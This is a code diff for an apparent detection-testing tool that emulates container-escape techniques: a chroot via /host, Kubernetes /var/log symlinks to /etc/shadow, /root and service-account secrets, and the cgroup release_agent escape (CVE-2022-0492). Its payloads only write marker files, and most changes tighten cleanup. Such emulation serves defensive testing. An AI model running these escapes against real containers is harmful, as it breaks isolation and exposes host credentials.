+                let host_root = Path::new("/host").exists().then(|| trusted_root("/host"));
+                if let Some(Err(e)) = &host_root {
+                    findings.push(format!(
+                        "[INFO] /host is there but not used: root would run what another user put in it ({e})"
+                    ));
+                }
+                if let Some(Ok(())) = host_root {
                     info!("[T1611-MOUNT] Found /host mount - attempting chroot escape");
                     findings.push(
                         "[WARNING] /host mount detected - common Docker host mount pattern"
                             .to_string(),
                     );
 
-                    let marker_cmd = format!(
-                        "touch {} && echo 'SignalBench T1611-MOUNT escape marker via /host - created at '$(date) > {}",
-                        host_marker_path, host_marker_path
-                    );
+                    let marker_cmd =
+                        marker_script(host_marker_path, "SignalBench T1611-MOUNT escape marker via /host");
                     let host_chroot = Command::new("chroot")
+                        .env("PATH", OTHER_ROOT_PATH)
                         .args(["/host", "sh", "-c", &marker_cmd])
                         .output()
                         .await;
@@ -2818,7 +3446,11 @@ impl AttackTechnique for SensitiveMountEscape {
                         )
                         .await
                     };
-                    log_verification("T1611-MOUNT", &id_check, true);
+                    log_verification(
+                        "T1611-MOUNT",
+                        &id_check,
+                        if_escaped("T1611-MOUNT", "Host filesystem access"),
+                    );
                     if id_check.verified {
                         findings.push(format!(
                             "[VERIFIED] chroot /host /etc/machine-id differs from container (host root reached): {}",
@@ -2852,127 +3484,30 @@ impl AttackTechnique for SensitiveMountEscape {
             info!("[T1611-MOUNT] Executing: Kubernetes /var/log symlink attack");
 
             let k8s_log_dir = "/var/log";
-            let symlink_marker = "/var/log/signalbench_k8s_escape";
-            let symlink_target = "/"; // Symlink to root filesystem
 
             // Check if /var/log is writable (common in K8s pods with hostPath: /var/log)
-            let log_test = format!("{}/signalbench_write_test", k8s_log_dir);
-            let write_test = Command::new("touch").args([&log_test]).output().await;
+            let (writable, finding) = touch_test(&format!("{k8s_log_dir}/signalbench_write_test")).await;
+            if writable {
+                findings.push(
+                    "[WARNING] /var/log is writable - K8s symlink attack possible".to_string(),
+                );
+                info!("[T1611-MOUNT] /var/log is writable - attempting symlink attack");
 
-            match write_test {
-                Ok(output) => {
-                    if output.status.success() {
-                        findings.push(
-                            "[WARNING] /var/log is writable - K8s symlink attack possible"
-                                .to_string(),
-                        );
-                        info!("[T1611-MOUNT] /var/log is writable - attempting symlink attack");
-
-                        // Clean up write test
-                        let _ = Command::new("rm").args(["-f", &log_test]).output().await;
-
-                        // Create symlink to root filesystem
-                        // This is the actual attack: ln -s / /var/log/signalbench_root
-                        info!(
-                            "[T1611-MOUNT] Executing: ln -s {} {}",
-                            symlink_target, symlink_marker
-                        );
-                        let symlink_result = Command::new("ln")
-                            .args(["-sf", symlink_target, symlink_marker])
-                            .output()
-                            .await;
-
-                        match symlink_result {
-                            Ok(output) => {
-                                if output.status.success() {
-                                    findings.push(format!(
-                                        "[CRITICAL] K8s /var/log symlink created: {} -> {}",
-                                        symlink_marker, symlink_target
-                                    ));
-                                    findings.push("[ESCAPE] K8s log reader can now access host root via this symlink!".to_string());
-                                    info!("[T1611-MOUNT] [CRITICAL] K8s symlink escape created: {} -> {}", symlink_marker, symlink_target);
-                                    artefacts.push(format!("symlink:{}", symlink_marker));
-
-                                    // Verify symlink is accessible
-                                    let ls_output = Command::new("ls")
-                                        .args(["-la", symlink_marker])
-                                        .output()
-                                        .await;
-
-                                    if let Ok(ls) = ls_output {
-                                        if ls.status.success() {
-                                            let ls_result = String::from_utf8_lossy(&ls.stdout);
-                                            findings.push(format!(
-                                                "[VERIFY] Symlink accessible: {}",
-                                                ls_result.trim()
-                                            ));
-
-                                            // Try to list through the symlink
-                                            let through_output = Command::new("ls")
-                                                .args([&format!("{}/etc", symlink_marker)])
-                                                .output()
-                                                .await;
-
-                                            if let Ok(through) = through_output {
-                                                if through.status.success() {
-                                                    findings.push("[ESCAPE] Can traverse through symlink to /etc".to_string());
-                                                    info!("[T1611-MOUNT] [CRITICAL] Symlink traversal to /etc successful");
-                                                }
-                                            }
-                                        }
-                                    }
-
-                                    // Create additional symlinks for common K8s escape targets
-                                    let additional_symlinks = [
-                                        ("/etc/shadow", "signalbench_k8s_shadow"),
-                                        ("/root", "signalbench_k8s_root"),
-                                        ("/var/run/secrets", "signalbench_k8s_secrets"),
-                                    ];
-
-                                    for (target, name) in &additional_symlinks {
-                                        let symlink_path = format!("{}/{}", k8s_log_dir, name);
-                                        info!(
-                                            "[T1611-MOUNT] Executing: ln -s {} {}",
-                                            target, symlink_path
-                                        );
-                                        let sym_result = Command::new("ln")
-                                            .args(["-sf", *target, &symlink_path])
-                                            .output()
-                                            .await;
-
-                                        if let Ok(out) = sym_result {
-                                            if out.status.success() {
-                                                findings.push(format!(
-                                                    "[CRITICAL] Additional symlink: {} -> {}",
-                                                    symlink_path, target
-                                                ));
-                                                artefacts.push(format!("symlink:{}", symlink_path));
-                                            }
-                                        }
-                                    }
-                                } else {
-                                    let stderr = String::from_utf8_lossy(&output.stderr);
-                                    findings.push(format!(
-                                        "[EXEC] K8s symlink creation - BLOCKED: {}",
-                                        stderr.trim()
-                                    ));
-                                }
-                            }
-                            Err(e) => {
-                                findings
-                                    .push(format!("[EXEC] K8s symlink creation - ERROR: {}", e));
-                            }
-                        }
-                    } else {
-                        findings.push(
-                            "[SAFE] /var/log is not writable - K8s symlink attack not possible"
-                                .to_string(),
-                        );
-                    }
+                // The actual attack: a log reader running as root follows these
+                for (target, name) in [
+                    ("/", "signalbench_k8s_escape"),
+                    ("/etc/shadow", "signalbench_k8s_shadow"),
+                    ("/root", "signalbench_k8s_root"),
+                    ("/var/run/secrets", "signalbench_k8s_secrets"),
+                ] {
+                    let link = format!("{k8s_log_dir}/{name}");
+                    info!("[T1611-MOUNT] Executing: ln -s {} {}", target, link);
+                    findings.push(attempt_symlink(target, &link).await);
                 }
-                Err(e) => {
-                    findings.push(format!("[EXEC] /var/log write test - ERROR: {}", e));
-                }
+            } else {
+                findings.push(format!(
+                    "[SAFE] /var/log is not writable - K8s symlink attack not possible ({finding})"
+                ));
             }
 
             // Also check for existing suspicious symlinks in /var/log (indicator of previous attack)
@@ -3010,7 +3545,7 @@ impl AttackTechnique for SensitiveMountEscape {
 
             // Write mount dump
             let mounts_file = format!("{}/mounts.txt", output_dir);
-            if let Ok(mut f) = File::create(&mounts_file) {
+            if let Ok(mut f) = private_file(&mounts_file) {
                 let mut mounts_dump = String::from("Mount Points\n");
                 mounts_dump.push_str(&"=".repeat(50));
                 mounts_dump.push('\n');
@@ -3026,7 +3561,7 @@ impl AttackTechnique for SensitiveMountEscape {
 
             // Write findings report
             let report_file = format!("{}/mount_escape_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let container_env = detect_container_environment_with_prefix("T1611-MOUNT");
                 let report = format!(
                     "SignalBench T1611-MOUNT - Sensitive Mount Escape Report\n{}\n\nContainer Environment:\n  Is Container: {}\n  Runtime: {:?}\n\nTotal Mounts: {}\nSensitive Mounts: {}\n\nFindings:\n{}\n",
@@ -3051,6 +3586,10 @@ impl AttackTechnique for SensitiveMountEscape {
                 "No sensitive mount escape vectors detected - mounts appear properly isolated"
                     .to_string()
             };
+            let message = host_qualified_verdict(
+                detect_container_environment_with_prefix("T1611-MOUNT").is_container,
+                message,
+            );
 
             info!("[T1611-MOUNT] Technique complete: {}", message);
 
@@ -3071,130 +3610,67 @@ impl AttackTechnique for SensitiveMountEscape {
                 artefacts.len()
             );
 
-            for artefact in artefacts {
-                // Special handling for symlink artefacts (format: "symlink:<path>")
-                if let Some(symlink_path) = artefact.strip_prefix("symlink:") {
-                    debug!("[T1611-MOUNT] Removing symlink: {}", symlink_path);
-
-                    // Use rm -f to remove symlinks (fs::remove_file also works for symlinks)
-                    let rm_result = Command::new("rm").args(["-f", symlink_path]).output().await;
-
-                    match rm_result {
-                        Ok(output) => {
-                            if output.status.success() {
-                                info!("[T1611-MOUNT] Removed K8s escape symlink: {}", symlink_path);
-                            } else {
-                                // Fallback: try fs::remove_file
-                                let path = Path::new(symlink_path);
-                                if path.is_symlink() {
-                                    if let Err(e) = fs::remove_file(path) {
-                                        warn!(
-                                            "[T1611-MOUNT] Failed to remove symlink {}: {}",
-                                            symlink_path, e
-                                        );
-                                    }
-                                }
-                            }
-                        }
-                        Err(_) => {
-                            // Fallback: try fs::remove_file
-                            let path = Path::new(symlink_path);
-                            if path.is_symlink() {
-                                if let Err(e) = fs::remove_file(path) {
-                                    debug!(
-                                        "[T1611-MOUNT] Could not remove symlink {}: {}",
-                                        symlink_path, e
-                                    );
-                                }
-                            }
-                        }
-                    }
+            let mut errors: Vec<String> = Vec::new();
+            // Pass 1: the chroot marker, while the output dir (and its
+            // bind_test) still exist (val110 PKC-17: the marker step ran
+            // after the dir was deleted, recreated bind_test, re-bound / onto
+            // it and left it behind).  Pass 2: files and directories.
+            for artefact in artefacts.iter().filter(|a| a.starts_with("chroot:")) {
+                // Format: "chroot:<root>:<path>"
+                let parts: Vec<&str> = artefact.splitn(3, ':').collect();
+                let [_, chroot_root, marker_path] = parts[..] else {
                     continue;
+                };
+                debug!(
+                    "[T1611-MOUNT] Removing host marker file via chroot to {}",
+                    chroot_root
+                );
+
+                // Re-bind / onto the chroot root (it is not /host),
+                // remembering whether this created the directory.
+                let need_remount = chroot_root != "/host";
+                let mut created_root = false;
+                if need_remount {
+                    if !Path::new(chroot_root).exists() {
+                        created_root = fs::create_dir(chroot_root).is_ok();
+                    }
+                    let _ = Command::new("mount")
+                        .args(["--bind", "/", chroot_root])
+                        .output()
+                        .await;
                 }
 
-                // Special handling for chroot marker files (format: "chroot:<root>:<path>")
-                if artefact.starts_with("chroot:") {
-                    let parts: Vec<&str> = artefact.splitn(3, ':').collect();
-                    if parts.len() == 3 {
-                        let chroot_root = parts[1];
-                        let marker_path = parts[2];
-                        debug!(
-                            "[T1611-MOUNT] Removing host marker file via chroot to {}",
-                            chroot_root
-                        );
-
-                        // First, need to re-mount if not /host
-                        let need_remount =
-                            !Path::new(chroot_root).exists() || chroot_root != "/host";
-
-                        if need_remount && chroot_root != "/host" {
-                            // Re-mount for cleanup
-                            let _ = fs::create_dir_all(chroot_root);
-                            let _ = Command::new("mount")
-                                .args(["--bind", "/", chroot_root])
-                                .output()
-                                .await;
-                        }
-
-                        // Remove marker file via chroot
-                        let cleanup_result = Command::new("chroot")
-                            .args([chroot_root, "rm", "-f", marker_path])
-                            .output()
-                            .await;
-
-                        match cleanup_result {
-                            Ok(output) => {
-                                if output.status.success() {
-                                    info!(
-                                        "[T1611-MOUNT] Removed host marker file: {}",
-                                        marker_path
-                                    );
-                                } else {
-                                    // Fallback: try local removal
-                                    if let Err(e) = fs::remove_file(marker_path) {
-                                        warn!(
-                                            "[T1611-MOUNT] Failed to remove host marker {}: {}",
-                                            marker_path, e
-                                        );
-                                    }
-                                }
-                            }
-                            Err(_) => {
-                                // Fallback: try local removal
-                                if let Err(e) = fs::remove_file(marker_path) {
-                                    debug!(
-                                        "[T1611-MOUNT] Could not remove host marker {}: {}",
-                                        marker_path, e
-                                    );
-                                }
-                            }
-                        }
-
-                        // Unmount if we remounted
-                        if need_remount && chroot_root != "/host" {
-                            let _ = Command::new("umount").args([chroot_root]).output().await;
-                        }
-                        continue;
-                    }
+                if let Err(e) =
+                    remove_host_marker("[T1611-MOUNT]", &["chroot", chroot_root], marker_path).await
+                {
+                    warn!("[T1611-MOUNT] {e}");
+                    errors.push(e);
                 }
 
-                let path = Path::new(artefact);
-                if path.is_dir() {
-                    debug!("[T1611-MOUNT] Removing directory: {}", artefact);
-                    if let Err(e) = fs::remove_dir_all(path) {
-                        warn!(
-                            "[T1611-MOUNT] Failed to remove directory {}: {}",
-                            artefact, e
-                        );
-                    }
-                } else if path.is_file() {
-                    debug!("[T1611-MOUNT] Removing file: {}", artefact);
-                    if let Err(e) = fs::remove_file(path) {
-                        warn!("[T1611-MOUNT] Failed to remove file {}: {}", artefact, e);
+                // Unmount if we remounted, and check it
+                if need_remount {
+                    match unmount_checked("[T1611-MOUNT]", chroot_root).await {
+                        Ok(()) => {
+                            if created_root {
+                                let _ = fs::remove_dir(chroot_root);
+                            }
+                        }
+                        Err(e) => {
+                            warn!("[T1611-MOUNT] {e}");
+                            errors.push(e);
+                        }
                     }
                 }
             }
 
+            let files: Vec<&String> = artefacts.iter().filter(|a| !a.starts_with("chroot:")).collect();
+            if let Err(e) = remove_artifacts(&files) {
+                errors.push(e);
+            }
+
+            if !errors.is_empty() {
+                return Err(format!("[T1611-MOUNT] Cleanup incomplete: {}", errors.join("; ")));
+            }
             info!("[T1611-MOUNT] Cleanup complete");
             Ok(())
         })
@@ -3240,6 +3716,7 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["root".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -3306,11 +3783,8 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
 
             // Create output directory
             debug!("[T1611-CGROUP] Creating output directory");
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611-CGROUP] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
+            let output_dir = private_output_dir("[T1611-CGROUP]", &output_dir)?;
+            artefacts.push(output_dir.clone());
 
             // Check CAP_SYS_ADMIN
             if has_sys_admin {
@@ -3352,7 +3826,7 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
 
                         // Save mtab content for analysis
                         let mtab_file = format!("{}/etc_mtab.txt", output_dir);
-                        if let Ok(mut f) = File::create(&mtab_file) {
+                        if let Ok(mut f) = private_file(&mtab_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(mtab_file);
                         }
@@ -3428,7 +3902,7 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
 
                         // Save mountinfo content
                         let mountinfo_file = format!("{}/proc_mountinfo.txt", output_dir);
-                        if let Ok(mut f) = File::create(&mountinfo_file) {
+                        if let Ok(mut f) = private_file(&mountinfo_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(mountinfo_file);
                         }
@@ -3438,7 +3912,7 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                             if line.contains(" / ") && line.contains("overlay") {
                                 findings.push(format!(
                                     "[INFO] Root overlay mount: {}",
-                                    if line.len() > 100 { &line[..100] } else { line }
+                                    head(line, 100)
                                 ));
                                 debug!("[T1611-CGROUP] Root overlay mount found in mountinfo");
                             }
@@ -3462,7 +3936,7 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                     if output.status.success() {
                         findings.push("[EXEC] cat /proc/self/cgroup - SUCCESS".to_string());
                         let cgroup_file = format!("{}/self_cgroup.txt", output_dir);
-                        if let Ok(mut f) = File::create(&cgroup_file) {
+                        if let Ok(mut f) = private_file(&cgroup_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(cgroup_file);
                         }
@@ -3485,7 +3959,7 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                     if output.status.success() {
                         findings.push("[EXEC] ls -la /sys/fs/cgroup - SUCCESS".to_string());
                         let ls_file = format!("{}/cgroup_listing.txt", output_dir);
-                        if let Ok(mut f) = File::create(&ls_file) {
+                        if let Ok(mut f) = private_file(&ls_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(ls_file);
                         }
@@ -3508,7 +3982,7 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                     if output.status.success() {
                         findings.push("[EXEC] findmnt -t cgroup,cgroup2 - SUCCESS".to_string());
                         let findmnt_file = format!("{}/cgroup_mounts.txt", output_dir);
-                        if let Ok(mut f) = File::create(&findmnt_file) {
+                        if let Ok(mut f) = private_file(&findmnt_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(findmnt_file);
                         }
@@ -3534,6 +4008,14 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
 
                 // 4. mkdir cgroup test directory
                 let _ = fs::create_dir_all(&cgroup_test_dir);
+                let cgroups_before = fs::read_to_string("/proc/cgroups").unwrap_or_default();
+                let rdma_hierarchy_before = cgroup_v1_hierarchy(&cgroups_before, "rdma");
+                // cleanup fails while a controller is not back where it was
+                for controller in ["rdma", "memory"] {
+                    if let Some(h) = cgroup_v1_hierarchy(&cgroups_before, controller) {
+                        artefacts.push(format!("cgroup_v1:{controller}:{h}"));
+                    }
+                }
 
                 // 5. mount -t cgroup -o rdma cgroup
                 info!(
@@ -3556,16 +4038,26 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                             artefacts.push(cgroup_test_dir.clone());
 
                             // 6. mkdir cgroup/x - Create cgroup
+                            // New, or not used: where the host has this
+                            // hierarchy mounted already it is the same one, and
+                            // a cgroup x in it is someone's
                             info!("[T1611-CGROUP] Executing: mkdir {}", cgroup_test_subdir);
-                            let _ = fs::create_dir_all(&cgroup_test_subdir);
+                            let child_made = fs::create_dir(&cgroup_test_subdir).is_ok();
+                            if !child_made {
+                                findings.push(format!("[EXEC] mkdir {cgroup_test_subdir} - BLOCKED"));
+                            }
 
                             // 7. echo 1 > notify_on_release
                             let notify_path = format!("{}/notify_on_release", cgroup_test_subdir);
                             info!("[T1611-CGROUP] Executing: echo 1 > {}", notify_path);
-                            let notify_result = Command::new("bash")
-                                .args(["-c", &format!("echo 1 > {}", notify_path)])
-                                .output()
-                                .await;
+                            let notify_result = if child_made {
+                                Command::new("bash")
+                                    .args(["-c", &echo_line("1", &notify_path)])
+                                    .output()
+                                    .await
+                            } else {
+                                Err(std::io::Error::other("no cgroup of the run's own"))
+                            };
 
                             if let Ok(output) = notify_result {
                                 if output.status.success() {
@@ -3582,14 +4074,14 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
 
                             // 8. Read release_agent path
                             let release_agent_path = format!("{}/release_agent", cgroup_test_dir);
-                            if Path::new(&release_agent_path).exists() {
-                                info!("[T1611-CGROUP] Executing: cat {}", release_agent_path);
-                                if let Ok(content) = fs::read_to_string(&release_agent_path) {
-                                    findings.push(format!(
-                                        "[INFO] Current release_agent: '{}'",
-                                        content.trim()
-                                    ));
-                                }
+                            info!("[T1611-CGROUP] Executing: cat {}", release_agent_path);
+                            // Put back below: nothing is set that could not be read
+                            let agent_before = fs::read_to_string(&release_agent_path).ok();
+                            if let (Some(content), true) = (&agent_before, child_made) {
+                                findings.push(format!(
+                                    "[INFO] Current release_agent: '{}'",
+                                    content.trim()
+                                ));
 
                                 // 9. Create and set release_agent payload for intrusive escape test
                                 let host_marker_path: &str =
@@ -3600,10 +4092,13 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                                 // Create the actual payload script that creates a marker file
                                 info!("[T1611-CGROUP] Creating release_agent payload script");
                                 let payload_content = format!(
-                                    "#!/bin/sh\n# SignalBench T1611-CGROUP escape marker creation\ntouch {} && echo 'SignalBench T1611-CGROUP escape marker - CVE-2022-0492 - created at '$(date) > {}\n",
-                                    host_marker_path, host_marker_path
+                                    "#!/bin/sh\n# SignalBench T1611-CGROUP escape marker creation\n{}\n",
+                                    marker_script(
+                                        host_marker_path,
+                                        "SignalBench T1611-CGROUP escape marker - CVE-2022-0492"
+                                    )
                                 );
-                                if let Err(e) = fs::write(&actual_payload_path, &payload_content) {
+                                if let Err(e) = write_private(&actual_payload_path, &payload_content) {
                                     findings
                                         .push(format!("[EXEC] payload creation - ERROR: {}", e));
                                 } else {
@@ -3620,18 +4115,26 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                                         .await;
                                 }
 
+                                let on_host = kernel_runs_ours(
+                                    detect_container_environment_with_prefix("T1611-CGROUP").is_container,
+                                    &actual_payload_path,
+                                );
+                                let agent = release_agent_target(on_host, &actual_payload_path);
+                                if !on_host {
+                                    findings.push(format!(
+                                        "[INFO] In a container (or another root than the host's) release_agent names {agent}, which does not exist on the host: the attempt is made, nothing runs there"
+                                    ));
+                                }
+
                                 // Write payload path to release_agent
                                 info!(
                                     "[T1611-CGROUP] Executing: echo {} > {}",
-                                    actual_payload_path, release_agent_path
+                                    agent, release_agent_path
                                 );
                                 let release_result = Command::new("bash")
                                     .args([
                                         "-c",
-                                        &format!(
-                                            "echo {} > {}",
-                                            actual_payload_path, release_agent_path
-                                        ),
+                                        &echo_line(agent, &release_agent_path),
                                     ])
                                     .output()
                                     .await;
@@ -3656,10 +4159,7 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                                     // Write our PID to cgroup.procs to move into the cgroup
                                     let cgroup_procs =
                                         format!("{}/cgroup.procs", cgroup_test_subdir);
-                                    let trigger_cmd = format!(
-                                        "sh -c 'echo $$ > {} && exit 0' 2>/dev/null || true",
-                                        cgroup_procs
-                                    );
+                                    let trigger_cmd = trigger_line(&cgroup_procs);
                                     let trigger_result = Command::new("bash")
                                         .args(["-c", &trigger_cmd])
                                         .output()
@@ -3685,17 +4185,25 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                                                 "[T1611-CGROUP] Polling for release_agent marker '{}' (timeout 10s, interval 500ms)",
                                                 host_marker_path
                                             );
-                                            let marker_check = poll_for_path(
+                                            let mut marker_check = poll_for_path(
                                                 "T1611-CGROUP",
                                                 host_marker_path,
                                                 10_000,
                                                 500,
                                             )
                                             .await;
+                                            if marker_check.verified && !is_own_file(host_marker_path) {
+                                                marker_check = VerificationResult {
+                                                    verified: false,
+                                                    evidence: format!(
+                                                        "what is at '{host_marker_path}' is not the run's marker"
+                                                    ),
+                                                };
+                                            }
                                             log_verification(
                                                 "T1611-CGROUP",
                                                 &marker_check,
-                                                true,
+                                                if_escaped("T1611-CGROUP", "Host filesystem access"),
                                             );
                                             cgroup_verification_emitted = true;
                                             if marker_check.verified {
@@ -3706,7 +4214,11 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                                                     marker_check.evidence
                                                 ));
                                                 artefacts.push(host_marker_path.to_string());
-                                                info!("[T1611-CGROUP] [CRITICAL] Container escape via release_agent SUCCESSFUL");
+                                                if detect_container_environment_with_prefix("T1611-CGROUP").is_container {
+                                                    info!("[T1611-CGROUP] [CRITICAL] Container escape via release_agent SUCCESSFUL");
+                                                } else {
+                                                    info!("[T1611-CGROUP] release_agent ran as root on a host (not a container: no escape involved)");
+                                                }
                                             } else {
                                                 findings.push(format!(
                                                     "[UNVERIFIED] release_agent did not execute: {}",
@@ -3726,11 +4238,58 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                                 }
                             }
 
-                            // Cleanup: unmount
-                            let _ = Command::new("umount")
-                                .args([&cgroup_test_dir])
-                                .output()
-                                .await;
+                            // Cleanup (val110 PKC-08): a cgroup v1 hierarchy that
+                            // still has a child cgroup survives umount, keeping
+                            // rdma away from cgroup v2 and release_agent
+                            // pointing at a /tmp script, until reboot.  Remove
+                            // the child, clear release_agent, then unmount, and
+                            // check each step.
+                            if child_made {
+                                if let Err(e) = fs::remove_dir(&cgroup_test_subdir) {
+                                    warn!("[T1611-CGROUP] rmdir {cgroup_test_subdir}: {e}");
+                                    findings.push(format!(
+                                        "[WARNING] rmdir {cgroup_test_subdir} failed: {e}"
+                                    ));
+                                }
+                            }
+                            if let Some(before) = &agent_before {
+                                if let Err(e) = restore_release_agent(&release_agent_path, before) {
+                                    warn!("[T1611-CGROUP] {e}");
+                                    findings.push(format!("[WARNING] {e}"));
+                                    artefacts.push(format!("not_undone:{e}"));
+                                }
+                            }
+                            if !wait_for_cgroup_v1_root_only("rdma").await {
+                                warn!("[T1611-CGROUP] child cgroup of the rdma hierarchy still being freed");
+                            }
+                            if let Err(e) = unmount_checked("[T1611-CGROUP]", &cgroup_test_dir).await {
+                                warn!("[T1611-CGROUP] {e}");
+                                findings.push(format!("[WARNING] {e}"));
+                            }
+                            let expected = rdma_hierarchy_before.unwrap_or(0);
+                            let mut released =
+                                wait_for_cgroup_v1_hierarchy("rdma", expected).await;
+                            if released.is_err() && expected == 0 {
+                                // The root outlived the umount (its child was not
+                                // freed yet): mount it again, now childless, and
+                                // unmount, which destroys it.
+                                debug!("[T1611-CGROUP] rdma hierarchy outlived umount; remounting to release it");
+                                let _ = Command::new("mount")
+                                    .args(["-t", "cgroup", "-o", "rdma", "cgroup", &cgroup_test_dir])
+                                    .output()
+                                    .await;
+                                if let Err(e) = unmount_checked("[T1611-CGROUP]", &cgroup_test_dir).await {
+                                    warn!("[T1611-CGROUP] {e}");
+                                }
+                                released = wait_for_cgroup_v1_hierarchy("rdma", expected).await;
+                            }
+                            match released {
+                                Ok(()) => debug!("[T1611-CGROUP] rdma hierarchy released"),
+                                Err(e) => {
+                                    warn!("[T1611-CGROUP] {e}");
+                                    findings.push(format!("[WARNING] {e}"));
+                                }
+                            }
                         } else {
                             findings.push(format!(
                                 "[EXEC] mount -t cgroup - BLOCKED: {}",
@@ -3756,10 +4315,11 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
                 if let Ok(output) = mount_memory {
                     if output.status.success() {
                         findings.push("[CRITICAL] mount -t cgroup -o memory - SUCCESS".to_string());
-                        let _ = Command::new("umount")
-                            .args([&cgroup_test_dir])
-                            .output()
-                            .await;
+                        let _ = wait_for_cgroup_v1_root_only("memory").await;
+                        if let Err(e) = unmount_checked("[T1611-CGROUP]", &cgroup_test_dir).await {
+                            warn!("[T1611-CGROUP] {e}");
+                            findings.push(format!("[WARNING] {e}"));
+                        }
                     }
                 }
             }
@@ -3834,7 +4394,7 @@ impl AttackTechnique for CgroupReleaseAgentEscape {
             // Simulate payload creation
             if simulate_payload {
                 let payload_file = format!("{}/simulated_escape_payload.sh", output_dir);
-                if let Ok(mut f) = File::create(&payload_file) {
+                if let Ok(mut f) = private_file(&payload_file) {
                     let payload = r#"#!/bin/bash
 # SignalBench T1611-CGROUP - Simulated cgroup Escape Payload
 # CVE-2022-0492 - cgroup release_agent container escape
@@ -3870,7 +4430,7 @@ echo "[SIMULATED] Reverse shell or other payload here"
 
             // Write findings report
             let report_file = format!("{}/cgroup_escape_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let container_env = detect_container_environment_with_prefix("T1611-CGROUP");
                 let report = format!(
                     "SignalBench T1611-CGROUP - cgroup Release Agent Escape Report\n{}\n\nCVE: CVE-2022-0492\n\nContainer Environment:\n  Is Container: {}\n  Runtime: {:?}\n\nCapabilities:\n  CAP_SYS_ADMIN: {}\n\ncgroup Mounts: {}\n\nFindings:\n{}\n",
@@ -3892,6 +4452,10 @@ echo "[SIMULATED] Reverse shell or other payload here"
                 "cgroup release_agent escape not feasible - missing required capabilities or mounts"
                     .to_string()
             };
+            let message = host_qualified_verdict(
+                detect_container_environment_with_prefix("T1611-CGROUP").is_container,
+                message,
+            );
 
             // If we never reached the poll_for_path verification phase
             // (preconditions not met or trigger blocked), emit a single
@@ -3906,7 +4470,7 @@ echo "[SIMULATED] Reverse shell or other payload here"
                         cgroup_mounts.len()
                     ),
                 };
-                log_verification("T1611-CGROUP", &result, false);
+                log_verification("T1611-CGROUP", &result, None);
                 findings.push(format!("[UNVERIFIED] {}", result.evidence));
             }
 
@@ -3928,40 +4492,30 @@ echo "[SIMULATED] Reverse shell or other payload here"
                 "[T1611-CGROUP] Starting cleanup of {} artefacts",
                 artefacts.len()
             );
+            let mut errors: Vec<String> = Vec::new();
 
             for artefact in artefacts {
-                // Special handling for host marker files created via release_agent
-                if artefact == "/tmp/signalbench_cgroup_escape_marker" {
-                    debug!("[T1611-CGROUP] Removing host marker file");
-                    // Try local removal first (marker is on host)
-                    if let Err(e) = fs::remove_file(artefact) {
-                        warn!(
-                            "[T1611-CGROUP] Failed to remove host marker {}: {}",
-                            artefact, e
-                        );
-                    } else {
-                        info!("[T1611-CGROUP] Removed host marker file: {}", artefact);
-                    }
+                // what the run itself could not put back
+                if let Some(e) = artefact.strip_prefix("not_undone:") {
+                    errors.push(e.to_string());
                     continue;
                 }
-
-                let path = Path::new(artefact);
-                if path.is_dir() {
-                    debug!("[T1611-CGROUP] Removing directory: {}", artefact);
-                    if let Err(e) = fs::remove_dir_all(path) {
-                        warn!(
-                            "[T1611-CGROUP] Failed to remove directory {}: {}",
-                            artefact, e
-                        );
+                // "cgroup_v1:<controller>:<hierarchy before the run>"
+                let undone = match artefact.strip_prefix("cgroup_v1:").and_then(|r| r.split_once(':')) {
+                    Some((controller, before)) => {
+                        wait_for_cgroup_v1_hierarchy(controller, before.parse().unwrap_or(0)).await
                     }
-                } else if path.is_file() {
-                    debug!("[T1611-CGROUP] Removing file: {}", artefact);
-                    if let Err(e) = fs::remove_file(path) {
-                        warn!("[T1611-CGROUP] Failed to remove file {}: {}", artefact, e);
-                    }
+                    None => remove_artifacts(&[artefact]),
+                };
+                if let Err(e) = undone {
+                    warn!("[T1611-CGROUP] {e}");
+                    errors.push(e);
                 }
             }
 
+            if !errors.is_empty() {
+                return Err(format!("[T1611-CGROUP] Cleanup incomplete: {}", errors.join("; ")));
+            }
             info!("[T1611-CGROUP] Cleanup complete");
             Ok(())
         })
@@ -3974,13 +4528,52 @@ echo "[SIMULATED] Reverse shell or other payload here"
 
 pub struct KernelModuleEscape {}
 
+/// The module names T1611-MODULE asks modprobe to load, for the event a
+/// sensor sees.  None is meant to exist; the last is not SignalBench's own
+/// name, and does on a machine kept for samples.
+const FAKE_MODULES: &[&str] =
+    &["signalbench_rootkit", "signalbench_backdoor", "signalbench_keylogger", "rootkit"];
+
+/// `modprobe <name>`, only for a module that is not there: one modprobe
+/// itself can resolve (a file, an alias, an `install` line) is left alone.
+/// `modprobe` is the program (tests use a stand-in).  Returns the finding.
+async fn load_missing_module(modprobe: &[&str], name: &str) -> String {
+    let run = |args: &[&str]| {
+        let mut c = Command::new(modprobe[0]);
+        c.args(&modprobe[1..]).args(args);
+        c
+    };
